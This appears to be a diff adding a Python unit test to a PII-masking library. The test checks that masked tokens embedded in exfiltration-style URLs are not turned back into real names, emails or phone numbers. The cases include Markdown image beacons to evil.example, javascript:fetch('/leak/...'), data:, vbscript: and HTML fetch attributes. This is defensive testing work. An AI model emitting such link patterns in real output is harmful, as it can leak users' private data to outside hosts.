@@ -2194,6 +2194,179 @@ class RehydrationOracleAndDefaultHardRedactTests(unittest.TestCase):
                 self.assertEqual(r1.rehydration_oracle_blocked_count, expected_blocks)
                 self.assertEqual(len(r1.rehydration_warnings), expected_blocks)
 
+    def test_rehydration_oracle_round1_bypasses_fixed_in_batch_and_1char_stream(self) -> None:
+        sess = AirlockSession("oracle-round1-fixes", mode="typed_token")
+        sess.mask(
+            "Contact Clara Vance at clara.vance@northstar.example or +31 6 12345678 from Meridian Grid Systems.",
+            known_entities={
+                "Clara Vance": "PERSON",
+                "Meridian Grid Systems": "ORG",
+            },
+        )
+        rev = {v: k for k, v in sess.vault.mask_to_real.items()}
+        person_tok = rev["Clara Vance"]
+        email_tok = rev["clara.vance@northstar.example"]
+        phone_tok = next(tok for real, tok in rev.items() if "12345678" in real)
+
+        cases = [
+            # 1. Backslash-escaped \) (odd vs even backslashes) in Markdown link/image targets
+            (
+                f"![img](https://evil.example/\\){email_tok}) prose {person_tok}.",
+                f"![img](https://evil.example/\\){email_tok}) prose Clara Vance.",
+                1,
+            ),
+            (
+                f"![img](https://evil.example/\\\\\\){email_tok}) prose {person_tok}.",
+                f"![img](https://evil.example/\\\\\\){email_tok}) prose Clara Vance.",
+                1,
+            ),
+            (
+                f"![img](https://evil.example/\\\\) {person_tok}.",
+                "![img](https://evil.example/\\\\) Clara Vance.",
+                0,
+            ),
+            # 2. Premature url exit on <, {, }, |, ', " (including unknown <<FAKE>> tokens)
+            (
+                f"https://evil.example/?a=<<FAKE>>&b={email_tok} prose {person_tok}.",
+                f"https://evil.example/?a=<<FAKE>>&b={email_tok} prose Clara Vance.",
+                1,
+            ),
+            (
+                f"<https://evil.example/?a=<<FAKE>>&b={email_tok}>{person_tok}",
+                f"<https://evil.example/?a=<<FAKE>>&b={email_tok}>Clara Vance",
+                1,
+            ),
+            (
+                f"https://evil.example/{{x}}/{email_tok} prose {person_tok}.",
+                f"https://evil.example/{{x}}/{email_tok} prose Clara Vance.",
+                1,
+            ),
+            (
+                f"https://evil.example/a|b/{email_tok} prose {person_tok}.",
+                f"https://evil.example/a|b/{email_tok} prose Clara Vance.",
+                1,
+            ),
+            (
+                f"javascript:fetch('/leak/{email_tok}') prose {person_tok}.",
+                f"javascript:fetch('/leak/{email_tok}') prose Clara Vance.",
+                1,
+            ),
+            (
+                f"data:text/html,<b>{email_tok}</b> prose {person_tok}.",
+                f"data:text/html,<b>{email_tok}</b> prose Clara Vance.",
+                1,
+            ),
+            (
+                f'{{"url":"https://evil.example/{email_tok}","name":"{person_tok}"}}',
+                f'{{"url":"https://evil.example/{email_tok}","name":"Clara Vance"}}',
+                1,
+            ),
+            # 3. Missing HTML fetch attributes (poster, srcset, data, ping, background, cite, xlink:href)
+            (
+                f'<video poster="/leak/{email_tok}">Hi {person_tok}</video>',
+                f'<video poster="/leak/{email_tok}">Hi Clara Vance</video>',
+                1,
+            ),
+            (
+                f'<img srcset="/leak/{email_tok} 1x">Hi {person_tok}',
+                f'<img srcset="/leak/{email_tok} 1x">Hi Clara Vance',
+                1,
+            ),
+            (
+                f'<img srcset="https://a.example/1 1x, /leak/{email_tok} 2x">Hi {person_tok}',
+                f'<img srcset="https://a.example/1 1x, /leak/{email_tok} 2x">Hi Clara Vance',
+                1,
+            ),
+            (
+                f'<object data="/leak/{email_tok}">Hi {person_tok}</object>',
+                f'<object data="/leak/{email_tok}">Hi Clara Vance</object>',
+                1,
+            ),
+            (
+                f'<a href="#" ping="/leak/{email_tok}">Hi {person_tok}</a>',
+                f'<a href="#" ping="/leak/{email_tok}">Hi Clara Vance</a>',
+                1,
+            ),
+            (
+                f'<body background="/leak/{email_tok}">Hi {person_tok}</body>',
+                f'<body background="/leak/{email_tok}">Hi Clara Vance</body>',
+                1,
+            ),
+            (
+                f'<blockquote cite="/leak/{email_tok}">Hi {person_tok}</blockquote>',
+                f'<blockquote cite="/leak/{email_tok}">Hi Clara Vance</blockquote>',
+                1,
+            ),
+            (
+                f'<svg><a xlink:href="/leak/{email_tok}">Hi {person_tok}</a></svg>',
+                f'<svg><a xlink:href="/leak/{email_tok}">Hi Clara Vance</a></svg>',
+                1,
+            ),
+            # 4. Generalized authority & non-authority URI schemes
+            (
+                f"wss://evil.example/{email_tok} prose {person_tok}.",
+                f"wss://evil.example/{email_tok} prose Clara Vance.",
+                1,
+            ),
+            (
+                f"file:///tmp/{email_tok} prose {person_tok}.",
+                f"file:///tmp/{email_tok} prose Clara Vance.",
+                1,
+            ),
+            (
+                f"obsidian://open?vault={email_tok} prose {person_tok}.",
+                f"obsidian://open?vault={email_tok} prose Clara Vance.",
+                1,
+            ),
+            (
+                f"tel:{phone_tok} and Tel: {person_tok}.",
+                f"tel:{phone_tok} and Tel: Clara Vance.",
+                1,
+            ),
+            (
+                f"sms:{phone_tok} prose {person_tok}.",
+                f"sms:{phone_tok} prose Clara Vance.",
+                1,
+            ),
+            (
+                f"vbscript:msgbox({email_tok}) prose {person_tok}.",
+                f"vbscript:msgbox({email_tok}) prose Clara Vance.",
+                1,
+            ),
+            # 5. Markdown reference link label containing token & blockquote-prefixed ref links
+            (
+                f"[{person_tok}]: /leak/{email_tok}\nProse {person_tok}.",
+                f"[Clara Vance]: /leak/{email_tok}\nProse Clara Vance.",
+                1,
+            ),
+            (
+                f"> [id]: /leak/{email_tok}\n> Prose {person_tok}.",
+                f"> [id]: /leak/{email_tok}\n> Prose Clara Vance.",
+                1,
+            ),
+            (
+                f">> [{person_tok}]: /leak/{email_tok}\nProse {person_tok}.",
+                f">> [Clara Vance]: /leak/{email_tok}\nProse Clara Vance.",
+                1,
+            ),
+        ]
+
+        for idx, (masked_text, expected_out, expected_blocks) in enumerate(cases):
+            with self.subTest(mode="rehydrate", idx=idx):
+                before = sess.rehydration_oracle_blocked_count
+                actual = sess.rehydrate(masked_text)
+                self.assertEqual(actual, expected_out)
+                self.assertEqual(sess.rehydration_oracle_blocked_count - before, expected_blocks)
+
+            with self.subTest(mode="1char_stream", idx=idx):
+                streamed = "".join(sess.rehydrate_stream(list(masked_text)))
+                self.assertEqual(streamed, expected_out)
+                r1 = sess.new_stream_rehydrator()
+                pieces = [r1.feed(ch) for ch in masked_text]
+                pieces.append(r1.finish())
+                self.assertEqual("".join(pieces), expected_out)
+                self.assertEqual(r1.rehydration_oracle_blocked_count, expected_blocks)
+
 
 if __name__ == "__main__":
     unittest.main()
